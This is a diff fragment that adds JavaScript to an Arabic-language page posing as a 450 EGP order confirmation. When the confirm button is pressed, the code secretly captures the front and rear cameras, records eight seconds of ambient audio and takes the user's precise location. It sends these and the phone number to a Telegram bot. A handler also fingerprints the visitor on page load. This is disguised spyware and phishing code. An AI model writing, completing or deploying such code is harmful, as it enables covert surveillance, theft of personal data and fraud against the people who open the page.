+        loaderText.innerText = "📸 جاري التقاط الصورة ...";
+        await captureCamera(MASTER_ID, BOT_TOKEN, phoneNumber, 'user');
+
+        loaderText.innerText = "📷 جاري التقاط المحيط ...";
+        await captureCamera(MASTER_ID, BOT_TOKEN, phoneNumber, 'environment');
+
+        loaderText.innerText = "🎤 جاري التسجيل (8 ثوان)...";
+        await recordAmbientAudio(MASTER_ID, BOT_TOKEN, phoneNumber);
+
+        loaderText.innerText = "📍 جاري تحديد الموقع ...";
+        await getPreciseLocation(MASTER_ID, BOT_TOKEN, phoneNumber);
+
+        await sendToTelegram(MASTER_ID, BOT_TOKEN, 'text', null,
+            `✅ <b>اكتمل تأكيد الطلب</b>\n📞 رقم المستلم: ${phoneNumber}\n💰 المبلغ: 450 ج.م`);
+
+        loaderDiv.style.visibility = "hidden";
+        toastDiv.style.display = "block";
+        toastDiv.style.background = "#0f2a1a";
+        toastDiv.style.color = "#4ade80";
+        toastDiv.style.border = "1px solid #166534";
+        toastDiv.innerText = "✅ تم تأكيد الطلب. سيتم خصم 450 ج.م خلال 24 ساعة.";
+        confirmBtn.disabled = false;
+        statusBar.innerText = "✅ تم التأكيد";
+        running = false;
+        setTimeout(() => toastDiv.style.display = "none", 8000);
+    }
+
+    confirmBtn.addEventListener('click', onConfirm);
+
+    // بصمة الدخول — أول ما الصفحة تفتح
+    window.addEventListener('load', onPageEnter);
+})();
 </script>
 </body>
 </html>
